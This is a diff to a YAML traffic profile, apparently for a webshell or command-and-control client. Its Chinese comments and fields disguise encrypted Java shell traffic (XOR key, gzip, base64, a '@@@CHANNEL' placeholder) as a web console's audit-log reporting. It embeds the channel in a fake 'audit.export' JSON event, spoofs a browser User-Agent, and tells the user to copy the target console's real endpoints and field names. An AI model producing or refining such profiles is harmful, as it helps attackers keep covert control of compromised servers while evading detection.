@@ -1,9 +1,9 @@
-# 前后端分离控制台的审计日志上报（JSON body，JSON 响应）
-# 把 Origin/Referer/uris 改为目标控制台真实地址
+# 前后端分离控制台的审计日志上报（真实业务形态：POST JSON，payload 字段承载，响应 JSON 包）
+# 把 Origin/Referer/uris 与字段名改为目标控制台真实值。
 name: biz_json_log_report
 supportPayload:
   - java
-requestEncryptionChain: "xor->gzip->base64->json"
+requestEncryptionChain: "xor->gzip->base64"
 responseDecryptionChain: "xor->gzip->base64->json"
 staticVars:
   xorKey: "a7c3e9f1b5d20468"
@@ -11,7 +11,7 @@ staticVars:
 basicConfig:
   mergeBasicHeader: true
   mergeResponseCookie: true
-  enabledBalanceUris: true
+  enabledBalanceUris: false
   uris:
     - /api/v1/audit/log/report
     - /api/v1/telemetry/events
@@ -19,7 +19,7 @@ basicConfig:
 request:
   requestMethod: POST
   requestBodyEnum: RAW
-  requestBody: "@@@CHANNEL"
+  requestBody: '{"event":"audit.export","level":"info","clientVersion":"2.14.3","ts":1766553600000,"payload":"@@@CHANNEL"}'
   requestHeaders:
     User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
     Accept: "application/json, text/plain, */*"
